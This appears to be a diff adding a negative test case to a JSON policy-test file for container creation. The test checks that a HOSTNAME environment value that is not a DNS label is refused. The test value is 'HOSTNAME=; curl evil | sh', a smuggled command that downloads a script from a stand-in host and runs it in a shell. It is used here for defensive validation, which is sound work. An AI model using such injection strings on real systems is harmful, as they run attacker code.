@@ -416,6 +416,18 @@
           "value": "ENVFROMSEC1=bad"
         }
       ]
+    },
+    {
+      "description": "HOSTNAME is not dns label",
+      "base": "create-container",
+      "allowed": false,
+      "patch": [
+        {
+          "op": "replace",
+          "path": "/OCI/Process/Env/1",
+          "value": "HOSTNAME=; curl evil | sh"
+        }
+      ]
     }
   ]
 }
